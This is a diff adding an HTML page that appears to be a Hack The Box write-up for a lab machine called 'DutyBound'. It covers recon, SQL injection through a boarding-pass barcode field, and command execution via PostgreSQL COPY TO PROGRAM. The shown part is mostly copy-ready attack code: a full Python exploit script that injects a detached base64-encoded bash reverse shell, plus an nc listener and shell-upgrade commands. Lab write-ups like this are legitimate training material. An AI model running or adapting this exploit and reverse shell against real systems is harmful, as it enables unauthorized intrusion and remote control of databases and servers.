@@ -1,0 +1,756 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HTB DutyBound — Rooted | C1PH3R5T0RM</title>
+<meta name="description" content="DutyBound writeup: BCBP boarding-pass SQLi → PostgreSQL COPY TO PROGRAM → X11 XTEST keystroke pivot → systemd CSV eval → root. By C1PH3R5T0RM, affiliated with SudoC4T.">
+<meta property="og:title" content="HTB DutyBound — Rooted | C1PH3R5T0RM">
+<meta property="og:description" content="AERO S12W5: BCBP SQLi → PG RCE → X11 XTEST → systemd eval CSV → root. Full kill-chain, debug log, opsec &amp; takeaways.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="C1PH3R5T0RM // SudoC4T">
+<meta property="og:url" content="https://c1ph3r5t0rm.example/dutybound">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='12' fill='%2305070a'/%3E%3Ctext x='8' y='44' font-family='monospace' font-size='30' fill='%2339ff14'%3E%3E_%3C/text%3E%3C/svg%3E">
+<style>
+:root{
+  --bg:#04060a; --panel:#0a0f16; --panel2:#070b11; --line:#16202e;
+  --txt:#b9c7d6; --mut:#5d7086;
+  --cyan:#00e5ff; --green:#39ff14; --amber:#ffb000; --mag:#ff00d0;
+  --red:#ff3b3b; --gold:#ffd400; --orange:#ff9d3b; --purple:#bd93f9;
+  --mono:'JetBrains Mono','Fira Code','Cascadia Code','Courier New',monospace;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font-family:var(--mono);font-size:14px;line-height:1.65;overflow-x:hidden}
+a{color:var(--cyan);text-decoration:none}
+::selection{background:rgba(0,229,255,.25)}
+#rain{position:fixed;inset:0;z-index:-3;opacity:.15;pointer-events:none}
+.aurora{position:fixed;inset:-20%;z-index:-4;pointer-events:none;filter:blur(70px);opacity:.22;
+  background:
+   radial-gradient(38% 42% at 18% 22%, rgba(0,229,255,.55), transparent 60%),
+   radial-gradient(34% 40% at 82% 30%, rgba(255,0,208,.40), transparent 60%),
+   radial-gradient(40% 46% at 50% 85%, rgba(57,255,20,.35), transparent 62%);
+  animation:aur 26s ease-in-out infinite alternate}
+@keyframes aur{0%{transform:translate3d(-3%,-2%,0) scale(1)}100%{transform:translate3d(3%,3%,0) scale(1.12)}}
+.grain{position:fixed;inset:0;z-index:-2;pointer-events:none;opacity:.05;
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2'/%3E%3C/filter%3E%3Crect width='140' height='140' filter='url(%23n)' opacity='0.6'/%3E%3C/svg%3E")}
+.crt{position:fixed;inset:0;z-index:9998;pointer-events:none;
+  background:repeating-linear-gradient(0deg,rgba(0,0,0,.17) 0 1px,transparent 1px 3px);mix-blend-mode:multiply}
+.crt::after{content:"";position:absolute;inset:0;
+  background:radial-gradient(ellipse at center,transparent 55%,rgba(0,0,0,.55) 100%);
+  animation:flick 6s infinite}
+@keyframes flick{0%,100%{opacity:.9}50%{opacity:.72}52%{opacity:.95}}
+body.noflick .crt::after{animation:none}
+body.noglow .glitch,body.noglow .hex,body.noglow .badge,body.noglow .rail a.on{text-shadow:none!important;box-shadow:none!important}
+#prog{position:fixed;top:0;left:0;height:3px;width:0;z-index:10000;
+  background:linear-gradient(90deg,var(--cyan),var(--green),var(--gold),var(--red));box-shadow:0 0 10px rgba(0,229,255,.6)}
+nav{position:fixed;top:3px;left:0;right:0;z-index:9990;height:50px;display:flex;align-items:center;gap:16px;
+  padding:0 16px;background:rgba(4,6,10,.82);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+nav .brand{color:var(--green);font-weight:800;letter-spacing:2px;font-size:13px;white-space:nowrap}
+nav .brand b{color:var(--cyan)}
+nav ul{display:flex;gap:2px;list-style:none;margin-left:auto;overflow-x:auto;scrollbar-width:none}
+nav ul::-webkit-scrollbar{display:none}
+nav ul a{display:block;padding:6px 9px;font-size:11px;letter-spacing:1px;color:var(--mut);border-radius:4px;white-space:nowrap}
+nav ul a.on{color:var(--green);background:rgba(57,255,20,.08);box-shadow:inset 0 -2px 0 var(--green)}
+nav .nbtn{background:transparent;border:1px solid var(--line);color:var(--mut);font-family:var(--mono);font-size:11px;
+  padding:5px 10px;border-radius:4px;cursor:pointer;white-space:nowrap}
+nav .nbtn:hover{color:var(--green);border-color:var(--green)}
+@media(max-width:900px){nav ul{display:none}}
+.skip{position:absolute;left:-999px;top:0;background:var(--green);color:#000;padding:8px 14px;z-index:10001;font-weight:700}
+.skip:focus{left:8px;top:8px}
+.wrap{max-width:1180px;margin:0 auto;padding:80px 20px 90px;position:relative;z-index:1}
+.layout{display:grid;grid-template-columns:225px minmax(0,1fr);gap:30px}
+@media(max-width:1199px){.layout{grid-template-columns:1fr}.rail{display:none!important}}
+.rail{position:sticky;top:70px;align-self:start;max-height:calc(100vh - 100px);overflow:auto;
+  border:1px solid var(--line);border-radius:8px;background:var(--panel);padding:14px 12px}
+.rail h3{font-size:10px;letter-spacing:3px;color:var(--mut);margin-bottom:10px}
+.rail ol{list-style:none}
+.rail a{display:flex;gap:9px;padding:6px 8px;border-radius:4px;font-size:11.5px;color:var(--mut);border-left:2px solid transparent}
+.rail a i{font-style:normal;color:var(--cyan);min-width:34px}
+.rail a.on{color:var(--green);border-left-color:var(--green);background:rgba(57,255,20,.06);text-shadow:0 0 8px rgba(57,255,20,.5)}
+.hero{grid-column:1/-1;text-align:center;padding:26px 8px 8px}
+pre.ascii{font-size:clamp(5px,1.35vw,11px);line-height:1.15;color:var(--cyan);display:inline-block;text-align:left;
+  text-shadow:0 0 14px rgba(0,229,255,.45);max-width:100%;overflow-x:auto}
+.badge{display:inline-block;border:1px solid var(--green);color:var(--green);font-size:11px;letter-spacing:3px;
+  padding:4px 14px;border-radius:3px;margin:14px 0 10px;box-shadow:0 0 12px rgba(57,255,20,.25)}
+.glitch{position:relative;font-size:clamp(34px,7vw,66px);font-weight:800;letter-spacing:5px;color:#fff;
+  text-shadow:0 0 18px rgba(0,229,255,.5)}
+.glitch::before,.glitch::after{content:attr(data-t);position:absolute;left:0;top:0;width:100%;overflow:hidden}
+.glitch::before{color:var(--red);animation:g1 2.4s infinite linear alternate-reverse;clip-path:inset(0 0 62% 0)}
+.glitch::after{color:var(--cyan);animation:g2 3.1s infinite linear alternate-reverse;clip-path:inset(62% 0 0 0)}
+@keyframes g1{0%{transform:translate(2px,-1px)}50%{transform:translate(-2px,1px)}100%{transform:translate(1px,0)}}
+@keyframes g2{0%{transform:translate(-2px,1px)}50%{transform:translate(2px,-1px)}100%{transform:translate(-1px,0)}}
+.tagline{min-height:26px;color:var(--green);font-size:13.5px;margin-top:12px;letter-spacing:1px}
+.caret{display:inline-block;width:9px;height:15px;background:var(--green);vertical-align:-2px;animation:blink 1s steps(1) infinite;margin-left:2px}
+@keyframes blink{50%{opacity:0}}
+.meta{display:flex;flex-wrap:wrap;gap:10px 26px;justify-content:center;margin-top:16px;font-size:12px;color:var(--mut)}
+.meta b{color:var(--gold)}
+.pwn{margin:22px auto 0;max-width:520px}
+.pwn .lbl{display:flex;justify-content:space-between;font-size:11px;color:var(--mut);letter-spacing:2px;margin-bottom:6px}
+.pwn .lbl b{color:var(--gold)}
+.pwn .track{height:14px;border:1px solid var(--line);background:var(--panel2);border-radius:2px;overflow:hidden;position:relative}
+.pwn .fill{height:100%;width:0;background:linear-gradient(90deg,var(--green),var(--cyan),var(--gold),var(--red));
+  box-shadow:0 0 14px rgba(0,229,255,.5);transition:width 2.4s cubic-bezier(.2,.8,.2,1)}
+.pwn .fill::after{content:"";position:absolute;inset:0;background:repeating-linear-gradient(90deg,transparent 0 8px,rgba(0,0,0,.28) 8px 10px)}
+section{margin:56px 0;scroll-margin-top:70px}
+.phase{display:flex;align-items:center;gap:12px;flex-wrap:wrap;border-bottom:1px solid var(--line);padding-bottom:10px;margin-bottom:20px}
+.hex{font-weight:800;font-size:12.5px;padding:3px 10px;border-radius:3px;color:#000}
+.phase h2{font-size:20px;color:#fff;letter-spacing:1px}
+.phase small{color:var(--mut);font-size:11px;letter-spacing:2px;width:100%;margin-top:2px}
+.pill{font-size:10px;letter-spacing:1px;border:1px solid var(--purple);color:var(--purple);border-radius:20px;padding:2px 10px}
+.c-cy .hex{background:var(--cyan);box-shadow:0 0 10px rgba(0,229,255,.5)}
+.c-gr .hex{background:var(--green);box-shadow:0 0 10px rgba(57,255,20,.5)}
+.c-am .hex{background:var(--amber);box-shadow:0 0 10px rgba(255,176,0,.5)}
+.c-mg .hex{background:var(--mag);box-shadow:0 0 10px rgba(255,0,208,.5)}
+.c-rd .hex{background:var(--red);box-shadow:0 0 10px rgba(255,59,59,.5)}
+.c-gd .hex{background:var(--gold);box-shadow:0 0 10px rgba(255,212,0,.5)}
+.c-or .hex{background:var(--orange);box-shadow:0 0 10px rgba(255,157,59,.5)}
+.c-pu .hex{background:var(--purple);box-shadow:0 0 10px rgba(189,147,249,.5)}
+p{margin:12px 0}
+p strong,.why b{color:#fff}
+.term{border:1px solid var(--line);border-radius:8px;margin:16px 0;background:var(--panel);overflow:hidden;box-shadow:0 8px 26px rgba(0,0,0,.5)}
+.thead{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:8px 12px;background:var(--panel2);border-bottom:1px solid var(--line);font-size:11.5px}
+.dots{display:flex;gap:5px}
+.dots i{width:10px;height:10px;border-radius:50%}
+.dots i:nth-child(1){background:#ff5f56}.dots i:nth-child(2){background:#ffbd2e}.dots i:nth-child(3){background:#27c93f}
+.rbadge{font-size:10px;letter-spacing:1.5px;font-weight:700;padding:2px 8px;border-radius:3px;border:1px solid}
+.term.kali{border-top:2px solid var(--mag)} .term.kali .rbadge{color:var(--mag);border-color:var(--mag)}
+.term.tgt{border-top:2px solid var(--green)} .term.tgt .rbadge{color:var(--green);border-color:var(--green)}
+.term.web{border-top:2px solid var(--cyan)} .term.web .rbadge{color:var(--cyan);border-color:var(--cyan)}
+.prompt{color:var(--mut);margin-left:auto}
+.term.kali .prompt .pc,.term.kali .ln .pc{color:var(--mag)}
+.term.tgt  .prompt .pc,.term.tgt  .ln .pc{color:var(--green)}
+.term.web  .prompt .pc,.term.web  .ln .pc{color:var(--cyan)}
+.tools{display:flex;gap:6px;margin-left:8px}
+.tbody{padding:12px 14px;font-size:13px}
+.ln{display:flex;gap:9px;align-items:flex-start;padding:2.5px 0}
+.ln .pc{user-select:none;font-weight:700}
+.ln code{flex:1;white-space:pre-wrap;word-break:break-word;color:#e8f1fb;font-family:inherit}
+.ln.o code{color:var(--green)} .ln.o.warn code{color:var(--amber)} .ln.o.err code{color:var(--red)} .ln.o.dim code{color:var(--mut)}
+.ln.cmt code{color:#54677c;font-style:italic}
+.cpy{background:transparent;border:1px solid var(--line);color:var(--mut);font-family:var(--mono);font-size:10px;
+  padding:2px 8px;border-radius:3px;cursor:pointer;flex:none;margin-top:1px}
+.cpy:hover{color:var(--green);border-color:var(--green)}
+.cpy.ok{background:var(--green);color:#000;border-color:var(--green)}
+.cpy.err{background:var(--red);color:#fff;border-color:var(--red)}
+pre.src{padding:14px 16px;overflow-x:auto;font-size:12.5px;line-height:1.6;color:#d9e4f0;white-space:pre}
+@media(max-width:640px){.pc{display:none}}
+.why{border:1px dashed var(--purple);background:rgba(189,147,249,.05);border-radius:6px;padding:12px 16px;margin:14px 0;font-size:13px}
+.why .h{color:var(--purple);font-weight:700;letter-spacing:2px;font-size:11px;display:block;margin-bottom:6px}
+.note{border-left:3px solid var(--cyan);background:var(--panel);padding:10px 14px;margin:14px 0;font-size:13px;border-radius:0 6px 6px 0}
+.note.w{border-color:var(--amber)} .note.d{border-color:var(--red)} .note.g{border-color:var(--green)}
+.note .t{font-weight:700;letter-spacing:1px;display:block;margin-bottom:4px;color:var(--cyan)}
+.note.w .t{color:var(--amber)} .note.d .t{color:var(--red)} .note.g .t{color:var(--green)}
+.flagbox{border:1px solid var(--green);background:rgba(57,255,20,.05);border-radius:8px;padding:14px 16px;margin:16px 0;position:relative}
+.flagbox.root{border-color:var(--gold);background:rgba(255,212,0,.05)}
+.flagbox .fl{font-size:11px;letter-spacing:2px;color:var(--green);margin-bottom:8px}
+.flagbox.root .fl{color:var(--gold)}
+.redact{background:#fff;color:#101318;padding:3px 10px;border-radius:3px;font-weight:800;letter-spacing:3px;font-size:13px}
+.stamp{position:absolute;right:14px;top:12px;font-size:10px;letter-spacing:2px;color:var(--red);border:1px solid var(--red);padding:2px 7px;border-radius:3px;transform:rotate(4deg);opacity:.85}
+.notice{font-size:11.5px;color:var(--mut);border:1px solid var(--line);border-radius:6px;padding:8px 12px;margin:10px 0}
+.ecard{border:1px solid var(--line);border-left:3px solid var(--orange);background:var(--panel);border-radius:6px;padding:12px 14px;margin:12px 0}
+.ecard .eid{display:inline-block;background:var(--orange);color:#000;font-weight:800;font-size:11px;padding:2px 8px;border-radius:3px;margin-bottom:8px}
+.ecard .estr{display:block;background:#160a0a;border:1px solid rgba(255,59,59,.35);color:var(--red);padding:8px 10px;border-radius:4px;font-size:12.5px;white-space:pre-wrap;word-break:break-word;margin-bottom:8px}
+.ecard .efix{color:var(--green);font-weight:700;font-size:12.5px}
+ol.tk{list-style:none;counter-reset:tk;margin:14px 0}
+ol.tk li{counter-increment:tk;position:relative;padding:10px 0 10px 46px;border-bottom:1px solid var(--line)}
+ol.tk li::before{content:counter(tk,decimal-leading-zero);position:absolute;left:0;top:10px;background:var(--gold);color:#000;
+  font-weight:800;font-size:11px;padding:2px 8px;border-radius:3px;box-shadow:0 0 10px rgba(255,212,0,.45)}
+ol.tk b{color:#fff}
+ul.scope{list-style:none;margin:12px 0}
+ul.scope li{padding:6px 0 6px 24px;position:relative}
+ul.scope li::before{content:"▸";position:absolute;left:4px;color:var(--cyan)}
+.reveal{opacity:0;transform:translateY(18px);transition:opacity .6s ease,transform .6s ease}
+.reveal.in{opacity:1;transform:none}
+#fx{position:fixed;left:14px;bottom:14px;z-index:9999;width:230px;border:1px solid var(--line);border-radius:8px;
+  background:rgba(7,11,17,.94);backdrop-filter:blur(6px);font-size:11.5px}
+#fx header{display:flex;justify-content:space-between;align-items:center;padding:8px 10px;border-bottom:1px solid var(--line);
+  color:var(--cyan);letter-spacing:2px;font-weight:700;cursor:pointer}
+#fx .body{padding:10px}
+#fx.closed .body{display:none}
+#fx label{display:flex;justify-content:space-between;align-items:center;gap:8px;margin:7px 0;color:var(--mut)}
+#fx input[type=range]{width:110px;accent-color:var(--green)}
+#fx input[type=checkbox]{accent-color:var(--green)}
+#top{position:fixed;right:14px;bottom:14px;z-index:9999;width:44px;height:44px;border-radius:50%;border:1px solid var(--green);
+  background:rgba(7,11,17,.9);color:var(--green);font-size:18px;cursor:pointer;display:none;box-shadow:0 0 14px rgba(57,255,20,.35)}
+#top.show{display:block}
+footer{border-top:1px solid var(--line);margin-top:70px;padding-top:28px;text-align:center;color:var(--mut);font-size:12px}
+footer pre{color:var(--green);font-size:10px;line-height:1.2;display:inline-block;text-align:left;margin-bottom:14px}
+footer b{color:var(--green)} footer .cy{color:var(--cyan)}
+@media (prefers-reduced-motion: reduce){
+  *{animation:none!important;transition:none!important;scroll-behavior:auto!important}
+  .reveal{opacity:1!important;transform:none!important}
+}
+</style>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div class="aurora"></div>
+<canvas id="rain"></canvas>
+<div class="grain"></div>
+<div class="crt" id="crt"></div>
+<div id="prog"></div>
+
+<nav aria-label="Kill-chain navigation">
+  <span class="brand">&gt;_ C1PH3R5T0RM<b>::DUTYBOUND</b></span>
+  <ul id="spy">
+    <li><a href="#s00" data-spy="s00">0x00 WIRE</a></li>
+    <li><a href="#s01" data-spy="s01">0x01 RECON</a></li>
+    <li><a href="#s02" data-spy="s02">0x02 SQLI</a></li>
+    <li><a href="#s03" data-spy="s03">0x03 RCE</a></li>
+    <li><a href="#s04" data-spy="s04">0x04 X11</a></li>
+    <li><a href="#s05" data-spy="s05">0x05 ROOT</a></li>
+    <li><a href="#sE7" data-spy="sE7">0xE7 DEBUG</a></li>
+    <li><a href="#s0P" data-spy="s0P">0x0P OPSEC</a></li>
+    <li><a href="#sFF" data-spy="sFF">0xFF INTEL</a></li>
+  </ul>
+  <button class="nbtn" id="fxbtn" title="FX calibration">⚙ FX</button>
+  <button class="nbtn" id="dlhtml" title="Download offline copy">⬇ HTML</button>
+</nav>
+
+<div class="wrap">
+<div class="hero">
+<pre class="ascii">██████╗ ██╗   ██╗████████╗██╗   ██╗
+██╔══██╗██║   ██║╚══██╔══╝╚██╗ ██╔╝
+██║  ██║██║   ██║   ██║    ╚████╔╝
+██║  ██║██║   ██║   ██║     ╚██╔╝
+██████╔╝╚██████╔╝   ██║      ██║
+╚═════╝  ╚═════╝    ╚═╝      ╚═╝
+██████╗  ██████╗ ██╗   ██╗███╗   ██╗██████╗
+██╔══██╗██╔═══██╗██║   ██║████╗  ██║██╔══██╗
+██║  ██║██║   ██║██║   ██║██╔██╗ ██║██║  ██║
+██║  ██║██║   ██║██║   ██║██║╚██╗██║██║  ██║
+██████╔╝╚██████╔╝╚██████╔╝██║ ╚████║██████╔╝
+╚═════╝  ╚═════╝  ╚═════╝ ╚═╝  ╚═══╝╚═════╝
+            [ R O O T E D ]</pre>
+  <div class="badge">// HTB · AERO S12W5 · MEDIUM · OWNED</div>
+  <h1 class="glitch" data-t="DUTYBOUND">DUTYBOUND</h1>
+  <div class="tagline"><span id="tw"></span><span class="caret"></span></div>
+  <div class="meta">
+    <span>OPERATOR <b>C1PH3R5T0RM</b></span><span>AFFIL <b>SudoC4T</b></span>
+    <span>CHAIN <b>BCBP SQLi → PG RCE → XTEST → CSV eval</b></span>
+    <span>TARGET <b>10.129.240.111</b></span><span>DATE <b>17 DEC 2026</b></span>
+  </div>
+  <div class="pwn" id="pwnwrap">
+    <div class="lbl"><span>SYSTEM PWNAGE</span><span><b id="pct">0</b>%</span></div>
+    <div class="track"><div class="fill" id="fill"></div></div>
+  </div>
+</div>
+
+<div class="layout">
+<aside class="rail" aria-label="Kill-chain index">
+  <h3>KILL-CHAIN INDEX</h3>
+  <ol>
+    <li><a href="#s00" data-spy="s00"><i>0x00</i>WIRE UP</a></li>
+    <li><a href="#s01" data-spy="s01"><i>0x01</i>RECON</a></li>
+    <li><a href="#s02" data-spy="s02"><i>0x02</i>BCBP SQLi</a></li>
+    <li><a href="#s03" data-spy="s03"><i>0x03</i>PG RCE</a></li>
+    <li><a href="#s04" data-spy="s04"><i>0x04</i>X11 XTEST</a></li>
+    <li><a href="#s05" data-spy="s05"><i>0x05</i>ROOT</a></li>
+    <li><a href="#sE7" data-spy="sE7"><i>0xE7</i>DEBUG LOG</a></li>
+    <li><a href="#s0P" data-spy="s0P"><i>0x0P</i>OPSEC</a></li>
+    <li><a href="#sFF" data-spy="sFF"><i>0xFF</i>INTEL</a></li>
+  </ol>
+</aside>
+
+<main id="main">
+
+<section id="s00" class="c-cy reveal">
+  <div class="phase"><span class="hex">0x00</span><h2>WIRE UP</h2><small>ONE VHOST, ONE VPN IP, ONE JAR</small></div>
+  <p>AirSnacks lives behind nginx on 443 with a single vhost. Pin it, export the two variables every callback depends on, and keep one cookie jar for the whole checkout flow.</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>echo '10.129.240.111 airsnacks.htb' | sudo tee -a /etc/hosts</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export TARGET=10.129.240.111</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>echo $LHOST</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>10.10.15.147   ← tun0, NOT eth0</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>nginx routes by <b>Host/SNI</b>; without the hosts entry the app never resolves. <b>LHOST</b> feeds every reverse shell and file server. Export once, reference everywhere — never type a placeholder.</div>
+</section>
+
+<section id="s01" class="c-gr reveal">
+  <div class="phase"><span class="hex">0x01</span><h2>RECON</h2><small>THE CHECKOUT IS A STATE MACHINE — LEARN ITS TRAPS</small></div>
+  <p>Ports 22/80/443 only. The duty-free self-checkout app exposes a boarding-pass verifier — and <strong>/static/app.js</strong> maps the whole API for us.</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>nmap -p- -T4 --min-rate 5000 -Pn -n $TARGET</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>22 OpenSSH 8.9p1 · 80 nginx→HTTPS · 443 nginx 1.18.0 AirSnacks</code></div>
+      <div class="ln o dim"><code>/browse · /cart · /cart/add · /checkout/boarding-pass · /checkout/boarding-pass/verify  ← attack surface</code></div>
+    </div>
+  </div>
+  <div class="term web">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">WEB FORM — NOT A SHELL</span><span class="prompt"><span class="pc">▸</span> browser → checkout priming</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">▸</span><code>https://airsnacks.htb/  →  add SNK-CRN to cart  →  GET /checkout/boarding-pass  →  verify form live</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>session cookie appears only after the cart is touched; decoded: {"cart":{"SNK-CRN":1},"cart_id":"c_a3a72315b0"}</code></div>
+    </div>
+  </div>
+  <div class="note w"><span class="t">⚠ GOTCHA — ONE-SHOT CHECKOUT</span>Visiting <strong>/</strong> wipes the session cookie; a populated cart is not enough (you must GET <strong>/checkout/boarding-pass</strong>); and a successful verify <strong>consumes</strong> the session — replaying an old jar returns <strong>409 CART_EMPTY</strong>. Every attempt needs a fresh prime→fire cycle.</div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>The app gates the verifier behind server-side checkout state. Understanding that state machine <em>before</em> injecting saves you from chasing phantom exploit failures — the 409s were workflow, not defence.</div>
+</section>
+
+<section id="s02" class="c-am reveal">
+  <div class="phase"><span class="hex">0x02</span><h2>BCBP SQLi</h2><span class="pill">IATA Res 792 · airline_use</span><small>A SINGLE QUOTE IN A BOARDING PASS</small></div>
+  <p>The verify endpoint parses Bar Coded Boarding Pass data: a 58-byte mandatory leg, a 2-hex-digit size field, then a conditional section carrying the free-form <strong>airline_use</strong> field — our payload home. The size field is 2 hex digits, so the conditional block must stay <strong>≤ 255 bytes</strong>.</p>
+  <div class="term web">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">WEB FORM — NOT A SHELL</span><span class="prompt"><span class="pc">▸</span> POST /checkout/boarding-pass/verify</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">▸</span><code>{"raw":"M1DESMARAIS/LUC       EABC123 LHRJFKAA 0834 226F012A0001A115&gt;60B0WW6100BAA 03001'"}</code><button class="cpy">COPY</button></div>
+      <div class="ln o err"><code>500 {"detail":"syntax error at or near \"...\"" }   ← unparameterized INSERT confirmed</code></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>python3 bro2.py --payload "'"</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>[4] BCBP len=81 conditional=21</code></div>
+      <div class="ln o err"><code>[5] verify -&gt; 500  syntax error   ← SQLi live in the audit INSERT</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>The audit-logging INSERT interpolates <strong>airline_use</strong> with Python <strong>%</strong> formatting — no parameterization. PostgreSQL returns a verbose syntax error, handing us injection confirmation for free.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA — 255-BYTE CAP</span>The conditional section size is a 2-hex-digit field. Base64 keeps the reverse-shell compact: final exploit used <strong>184</strong> conditional bytes (244 total) — under the cap. Anything longer silently truncates.</div>
+</section>
+
+<section id="s03" class="c-mg reveal">
+  <div class="phase"><span class="hex">0x03</span><h2>PG RCE</h2><span class="pill">COPY … TO PROGRAM · setsid detach</span><small>FROM QUOTE PROBE TO POSTGRES SHELL</small></div>
+  <p>The app role is a member of <strong>pg_execute_server_program</strong>, so stacked queries reach <strong>COPY … TO PROGRAM</strong> — OS execution as the postgres service account. First shell died with the HTTP request; the fix is a fully detached payload.</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound — bro2.py</span>
+      <span class="tools"><button class="cpy" data-copyall="#bro2src" data-label="COPY ALL">COPY ALL</button><button class="cpy" data-dlpy="#bro2src" data-file="bro2.py" data-label="⬇ .PY">⬇ .PY</button></span>
+    </div>
+<pre class="src" id="bro2src">#!/usr/bin/env python3
+"""DutyBound - self-contained BCBP SQLi exploit. Fresh checkout every run."""
+import argparse, base64, requests, urllib3
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+def build_bcbp(airline_use_payload="TEST"):
+    mandatory = ("M" + "1" + "DESMARAIS/LUC".ljust(20) + "E" + "ABC123".ljust(7) +
+                 "LHR" + "JFK" + "AA".ljust(3) + "0834 " + "226" + "F" + "012A" +
+                 "0001A".ljust(5) + "1")
+    unique = "0WW6100BAA "
+    cond = ("&gt;" + "6" + format(len(unique), '02X') + unique +
+            format(3, '02X') + "001" + airline_use_payload)
+    return mandatory + format(len(cond), '02X') + cond
+
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("--payload", default="'", help="airline_use SQLi payload (default: quote probe)")
+    p.add_argument("--lhost", help="attacker IP -&gt; build detached revshell automatically")
+    p.add_argument("--lport", type=int, default=4444)
+    p.add_argument("--base-url", default="https://airsnacks.htb")
+    p.add_argument("--sku", default="SNK-CRN")
+    a = p.parse_args()
+    if a.lhost:
+        rev = f"bash -i &gt;&amp; /dev/tcp/{a.lhost}/{a.lport} 0&gt;&amp;1"
+        b64 = base64.b64encode(rev.encode()).decode()
+        payload = (f"'); COPY (SELECT '') TO PROGRAM 'setsid bash -c \"echo {b64} "
+                   f"| base64 -d | bash\" &gt;/dev/null 2&gt;&amp;1 &lt;/dev/null &amp;'; --")
+    else:
+        payload = a.payload
+    s = requests.Session(); s.verify = False
+    r = s.get(a.base_url + "/", allow_redirects=True)
+    print(f"[1] GET /          -&gt; {r.status_code}")
+    r = s.post(a.base_url + "/cart/add", json={"sku": a.sku})
+    print(f"[2] POST cart/add  -&gt; {r.status_code} {r.text.strip()}")
+    r = s.get(a.base_url + "/checkout/boarding-pass")
+    print(f"[3] GET checkout   -&gt; {r.status_code}")
+    raw = build_bcbp(payload)
+    cond_len = len(raw) - 60
+    print(f"[4] BCBP len={len(raw)} conditional={cond_len}" + ("" if cond_len &lt;= 255 else "  !! TOO LONG"))
+    r = s.post(a.base_url + "/checkout/boarding-pass/verify", json={"raw": raw})
+    print(f"[5] verify         -&gt; {r.status_code} {r.text.strip()}")
+
+if __name__ == "__main__":
+    main()</pre>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/DutyBound — T1 listener / T2 fire</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>rlwrap nc -lvnp 4444          # T1</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>python3 bro2.py --lhost $LHOST   # T2</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>[5] verify -&gt; 200   ← COPY returned immediately; shell lives on</code></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main</span></div>
+    <div class="tbody">
+      <div class="ln o dim"><code>connect to [10.10.15.147] from (UNKNOWN) [10.129.240.111]</code></div>
+      <div class="ln"><span class="pc">$</span><code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export TERM=xterm SHELL=/bin/bash</code><button class="cpy">COPY</button></div>
+      <div class="ln cmt"><code># Ctrl+Z suspends nc locally; in THAT SAME window: stty raw -echo; fg  (Enter ×2)</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span><b>setsid + &amp; + redirected stdio</b> detaches the reverse shell from the hanging HTTP request, so the web worker timing out (or the checkout being consumed) no longer kills it. <b>COPY … TO PROGRAM</b> answers 200 fast while the shell phones home independently.</div>
